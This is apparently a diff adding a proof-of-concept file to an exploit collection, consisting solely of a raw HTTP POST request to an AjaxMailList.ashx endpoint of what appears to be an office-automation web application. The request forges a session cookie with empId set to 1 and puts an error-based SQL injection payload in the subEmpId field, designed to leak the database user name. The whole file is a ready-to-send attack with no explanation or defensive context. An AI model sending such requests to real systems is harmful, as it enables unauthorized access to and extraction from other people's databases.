@@ -1,0 +1,7 @@
+POST /m/Dingding/Ajax/AjaxMailList.ashx HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 32
+Cookie: UserCookie={"empId":"1"}
+
+method=&subEmpId=1')and 1<user--
